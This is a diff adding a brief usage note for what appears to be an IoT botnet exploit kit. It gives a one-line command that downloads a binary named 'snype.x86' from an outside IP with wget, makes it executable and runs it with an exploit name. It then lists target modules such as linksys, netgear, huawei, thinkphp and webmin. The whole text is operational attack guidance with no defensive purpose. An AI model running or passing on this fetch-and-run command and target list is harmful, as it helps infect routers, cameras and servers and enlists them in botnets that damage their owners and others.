@@ -1,0 +1,18 @@
+use of exploit involes simply adding exploit name to end excute of payload
+ex.
+
+wget http://8.8.8.8/snype.x86; chmod 777 snype.x86; ./snype.x86 exploit;
+
+#use these lowercase pls
+linksys 
+netgear 
+netis 
+dreambox 
+webmin 
+jaws 
+zte 
+ssh 
+huawei 
+thinkphp 
+yarn 
+server
